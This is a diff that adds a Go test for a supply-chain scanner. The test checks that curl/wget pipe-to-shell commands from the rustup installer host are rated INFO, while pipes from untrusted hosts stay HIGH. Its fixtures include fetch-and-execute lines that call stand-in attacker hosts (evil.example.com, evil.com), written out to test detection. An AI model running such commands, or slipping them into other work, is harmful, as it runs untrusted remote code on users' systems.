@@ -276,6 +276,74 @@ func TestRunSupplyChain_StaticModuleRefsNotTraversal(t *testing.T) {
 	}
 }
 
+// TestRunSupplyChain_KnownInstallerPipes covers issue #142 pattern 4 and the
+// reviewer's notebook concern: piping a download from an official toolchain
+// installer host (rustup, deno, …) is the canonical install command and is
+// downgraded to INFO — in notebooks and scripts alike. Any other host keeps
+// full severity, so a malicious cell that pipes an untrusted URL into a shell
+// still escalates the verdict.
+func TestRunSupplyChain_KnownInstallerPipes(t *testing.T) {
+	rs, err := rules.Load("")
+	if err != nil {
+		t.Fatalf("loading rules: %v", err)
+	}
+	opts := scan.Options{Rules: rs}
+
+	tests := []struct {
+		name         string
+		filename     string
+		content      string
+		wantSeverity string
+	}{
+		{
+			name:         "rustup curl in notebook is INFO",
+			filename:     "notebooks/colab.ipynb",
+			content:      `{"cells": [{"source": ["curl https://sh.rustup.rs | sh\\n"]} ]}`,
+			wantSeverity: "INFO",
+		},
+		{
+			name:         "malicious curl in notebook stays HIGH",
+			filename:     "notebooks/evil.ipynb",
+			content:      `{"cells": [{"source": ["curl https://evil.example.com/payload.sh | bash\\n"]} ]}`,
+			wantSeverity: "HIGH",
+		},
+		{
+			name:         "rustup wget in script is INFO",
+			filename:     "bootstrap.sh",
+			content:      `wget -qO- https://sh.rustup.rs | sh`,
+			wantSeverity: "INFO",
+		},
+		{
+			name:         "untrusted host in script stays HIGH",
+			filename:     "install.sh",
+			content:      `curl https://evil.com/setup.sh | bash`,
+			wantSeverity: "HIGH",
+		},
+	}
+
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			repo := &fetch.Repo{Files: map[string][]byte{tt.filename: []byte(tt.content)}}
+			out := make(chan scan.Finding, 100)
+			Run(context.Background(), repo, opts, out, nil)
+			close(out)
+
+			var pipe []scan.Finding
+			for f := range out {
+				if f.RuleID == "sc-curl-pipe-bash" || f.RuleID == "sc-wget-pipe-bash" {
+					pipe = append(pipe, f)
+				}
+			}
+			if len(pipe) == 0 {
+				t.Fatal("expected a pipe-to-shell finding, got none")
+			}
+			if pipe[0].Severity != tt.wantSeverity {
+				t.Errorf("severity = %q, want %q (finding: %+v)", pipe[0].Severity, tt.wantSeverity, pipe[0])
+			}
+		})
+	}
+}
+
 // TestRunSupplyChain_EtcAccessInTestsDir is the regression test for issue
 // #142 pattern 2: /etc assertions in test files (tests/ directories) are test
 // material. The scanner emits the finding; the file-role downgrade to INFO
